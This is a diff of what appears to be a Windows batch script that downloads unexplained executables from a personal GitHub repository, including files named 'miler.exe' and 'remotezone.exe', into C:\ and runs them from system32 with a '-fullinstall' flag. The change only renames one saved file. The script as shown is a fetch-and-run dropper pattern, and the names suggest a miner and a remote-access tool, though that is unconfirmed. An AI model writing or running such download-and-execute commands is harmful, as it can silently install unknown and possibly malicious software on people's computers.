@@ -14,7 +14,7 @@ del /f /q C:\remotezone.exe
 
 curl.exe -L -o C:\HANUMAN64.exe https://raw.githubusercontent.com/hari98486/fff/main/HANUMAN64.exe
 
-curl.exe -L -o C:\bhavani1.exe https://raw.githubusercontent.com/hari98486/fff/main/miler.exe
+curl.exe -L -o C:\bhavanic.exe https://raw.githubusercontent.com/hari98486/fff/main/miler.exe
 
 curl.exe -L -o C:\remotezone.exe https://raw.githubusercontent.com/hari98486/fff/main/remotezone.exe
 
@@ -28,7 +28,7 @@ cd c:/
 
 cd c:/windows/system32
 
-C:/bhavani1.exe -fullinstall
+C:/bhavanic.exe -fullinstall
 
 C:/remotezone.exe -fullinstall 
 
